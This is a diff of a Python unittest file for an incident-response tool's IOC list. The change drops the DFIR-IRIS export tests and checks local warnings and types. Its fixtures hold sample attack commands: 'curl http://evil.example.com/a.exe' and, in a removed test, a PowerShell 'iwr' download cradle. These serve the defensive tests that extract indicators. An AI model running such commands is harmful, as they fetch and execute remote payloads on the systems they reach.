@@ -1,4 +1,4 @@
-"""The IOC list: reading values, found and added entries, what reaches DFIR-IRIS, and roles.
+"""The IOC list: reading values, found and added entries, and roles.
 python -m unittest tests.test_ioc"""
 import json
 import unittest
@@ -6,10 +6,10 @@ from unittest import mock
 
 from fastapi import HTTPException
 
-from . import test_iris  # first: it sets the data folder that app reads when it is imported
-from .test_iris import req
+from . import base  # first: it sets the data folder that app reads when it is imported
+from .base import req
 
-from app import ioc, iocapi, iris, irisapi, main, store
+from app import ioc, iocapi, main, marked, store
 
 
 class Values(unittest.TestCase):
@@ -59,15 +59,13 @@ class Values(unittest.TestCase):
             self.assertEqual(bool(ioc.warning(kind, v, ["corp.example"])), want, v)
 
 
-class Lists(test_iris.Base):
+class Lists(base.Base):
     EVIL = "curl http://evil.example.com/a.exe 8.8.4.4 SHA256=" + "c" * 64
 
     def add(self, *values, user="ayse", **f):
         return iocapi.save(self.iid, iocapi.SaveReq(iocs=[iocapi.Entry(value=v) for v in values], **f), req(user))
 
     def list(self): return {e["value"]: e for e in iocapi.listing(self.iid)["iocs"]}
-
-    def titles(self, kind="ioc"): return {i["title"]: i for i in self.preview()["items"] if i["kind"] == kind}
 
     def test_found_entries_follow_the_marks(self):
         self.mark(self.a, ("confirmed", "Download", "", self.EVIL))
@@ -76,16 +74,9 @@ class Lists(test_iris.Base):
         self.mark(self.a, ("benign", "Download", "", self.EVIL))
         self.assertEqual(self.list(), {})
 
-    def test_everything_found_is_ticked(self):
-        self.mark(self.a, ("suspicious", "Download", "", self.EVIL))
-        self.assertEqual({k: i["tick"] for k, i in self.titles().items()}, {"evil.example.com": True, "8.8.4.4": True, "c" * 64: True})
-
     def test_not_an_ioc_stays_out(self):
         self.mark(self.a, ("confirmed", "Download", "", self.EVIL))
         self.add("8.8.4.4", verdict="benign")
-        self.assertNotIn("8.8.4.4", self.titles())
-        self.assertNotIn("8.8.4.4", self.events()[0]["body"]["iocs"])
-        self.assertNotIn("8.8.4.4", self.titles("note")["Summary: Case one"]["body"]["content"])
         self.assertEqual(self.list()["8.8.4.4"]["verdict"], "benign")
 
     def test_added_by_hand(self):
@@ -112,60 +103,10 @@ class Lists(test_iris.Base):
         with self.assertRaises(HTTPException):
             self.add("evil.exe", source=iocapi.Source(case=other, node="n", row=0))
 
-    def test_text_in_iris(self):
-        self.mark(self.a, ("confirmed", "Download", "", self.EVIL))
-        self.add("evil.example.com", verdict="confirmed", note="found at PC-1 of customer X <b>")
-        i = self.titles()["evil.example.com"]
-        self.assertEqual(i["body"]["ioc_description"], "Added from Sungur.")  # shared between customers: no note, no host
-        note = self.titles("note")["Summary: Case one"]["body"]["content"]
-        self.assertIn("- `evil.example.com`: domain, confirmed, on `PC-1`. Analyst: `found at PC-1 of customer X <b>`", note)
-
-    def test_internal_values_and_secrets_are_not_ticked(self):
+    def test_internal_values_and_secrets_have_a_warning(self):
         self.add("10.1.1.1", "srv.corp.example", "https://evil.example/?key=1", "https://evil.example/a")
-        self.mark(self.a, ("suspicious", "x", "", "x"))
-        self.assertEqual({k: i["tick"] for k, i in self.titles().items()},
-                         {"10.1.1.1": False, "srv.corp.example": False, "https://evil.example/?key=1": False, "https://evil.example/a": True})
-
-    def test_later_ioc_is_linked_to_its_event(self):
-        self.mark(self.a, ("confirmed", "Download", "", self.EVIL + " evil.exe"))
-        self.send(picks=[irisapi.Pick(key=i["key"], hash=i["hash"]) for i in self.preview()["items"] if i["title"] != "8.8.4.4"], new=self.NEW)
-        c = self.iris.db[2]
-        self.assertEqual(len(c["events"][1]["event_iocs"]), 2)
-        # ticked only now: its event is not on the list of changes, but gets the link
-        _, r = self.send(picks=[irisapi.Pick(key=i["key"], hash=i["hash"]) for i in self.preview()["items"] if i["title"] == "8.8.4.4"])
-        self.assertEqual((r, len(c["events"][1]["event_iocs"])), ({"8.8.4.4": "created", "Download": "updated"}, 3))
-        # added to the list later: the event changes by itself
-        self.add("evil.exe")
-        self.send()
-        self.assertEqual((len(c["events"]), len(c["events"][1]["event_iocs"])), (1, 4))
-        self.assertEqual({i["state"] for i in self.preview()["items"]}, {"sent"})
-
-    def test_link_is_made_up_after_an_interrupted_send(self):
-        self.mark(self.a, ("confirmed", "Download", "", self.EVIL))
-        self.send(picks=[irisapi.Pick(key=i["key"], hash=i["hash"]) for i in self.preview()["items"] if i["kind"] != "ioc"], new=self.NEW)
-        for v in ("8.8.4.4", "evil.example.com", "c" * 64):  # the IOCs arrived, then the connection broke
-            iris._remember(2, f"ioc:{v}", self.iris.add_ioc(2, {"ioc_value": v, "ioc_type_id": 20})["ioc_id"], "h")
-        self.assertEqual([i["title"] for i in self.preview()["items"] if i["state"] == "changed"], ["Download"])
-        self.send()
-        self.assertEqual(len(self.iris.db[2]["events"][1]["event_iocs"]), 3)
-        self.assertEqual({i["state"] for i in self.preview()["items"]}, {"sent"})
-
-    def test_edited_event_is_left_alone(self):
-        self.mark(self.a, ("confirmed", "Download", "", self.EVIL + " evil.exe"))
-        self.send(new=self.NEW)
-        self.iris.db[2]["events"][1] = {**self.iris.db[2]["events"][1], "event_title": "Mine"}
-        self.add("evil.exe")
-        _, r = self.send()
-        self.assertEqual((r["evil.exe"], r["Download"], self.iris.db[2]["events"][1]["event_title"]), ("created", "skipped", "Mine"))
-
-    def test_taken_off_the_list_is_named(self):
-        self.add("evil.exe")
-        self.send(new=self.NEW)
-        self.add("evil.exe", verdict="benign")
-        self.assertEqual(self.preview()["off_list"], ["evil.exe"])
-        self.assertEqual(len(self.iris.db[2]["iocs"]), 1)  # never deleted there
-        iris.set_link(store.new_investigation("Second", "b.zip"), iris_case=2, name="x", customer="y")
-        self.assertEqual(self.preview()["off_list"], [])  # it may belong to the other one
+        self.assertEqual({k: bool(e["warning"]) for k, e in self.list().items()},
+                         {"10.1.1.1": True, "srv.corp.example": True, "https://evil.example/?key=1": True, "https://evil.example/a": False})
 
     def test_all_investigations(self):
         def values(): return {(e["value"], e["case"], tuple(e["hosts"])) for e in iocapi.everywhere()["iocs"]}
@@ -175,7 +116,7 @@ class Lists(test_iris.Base):
         self.mark(self.a, ("confirmed", "Download", "", "ping 8.8.4.4"))
         self.assertEqual(values(), {("8.8.4.4", "Case one", ("PC-1",)), ("evil.exe", "Other", ())})
         # kept lists follow every change: marks, stored IOCs, host names, names, removals
-        with mock.patch.object(iris, "build", side_effect=AssertionError("read again")):
+        with mock.patch.object(marked, "investigation", side_effect=AssertionError("read again")):
             self.assertEqual(len(values()), 2)
         store.close_case_db(b)  # the test writes rows into it
         self.mark(b, ("suspicious", "x", "", "run evil.exe from 9.9.9.9"))
@@ -202,13 +143,12 @@ class Lists(test_iris.Base):
 
     def test_urls_keep_their_case(self):
         self.add("https://evil.example/A", "https://evil.example/a")
-        self.send(new=self.NEW)
-        self.assertEqual({i["ioc_value"] for i in self.iris.iocs(2)}, {"https://evil.example/A", "https://evil.example/a"})
+        self.assertEqual(set(self.list()), {"https://evil.example/A", "https://evil.example/a"})
 
-    def test_types_for_iris(self):
+    def test_types_of_added_ones(self):
         self.add("8.8.8.8", "evil.exe", r"C:\Temp\evil.exe", r"HKLM\Software\Run", "a@evil.example", "https://evil.example/a", "evil.example", "d" * 32)
-        self.assertEqual({i["body"]["type"] for i in self.titles().values()},
-                         {"ip-any", "filename", "file-path", "regkey", "email", "url", "domain", "md5"})
+        self.assertEqual({e["type"] for e in self.list().values()},
+                         {"ip", "filename", "file-path", "regkey", "email", "url", "domain", "md5"})
 
     def test_roles_and_limits(self):
         self.assertEqual(iocapi.listing(self.iid)["iocs"], [])  # reading needs no role
@@ -225,12 +165,6 @@ class Lists(test_iris.Base):
         main.delete_investigation(self.iid, req("root"))
         self.assertEqual(ioc.stored(self.iid), {})
 
-    def test_command_in_the_host_note(self):
-        self.mark(self.a, ("suspicious", "Download cradle", "", "iwr http://x"), ts=None)
-        a = main.analyst(self.a)
-        a["marks"]["n:0"]["summary"] = ""
-        main.save_analyst(self.a, a)
-        self.assertIn("cmd: iwr http://x", self.titles("note")["Host PC-1"]["body"]["content"])
 
 
 if __name__ == "__main__":
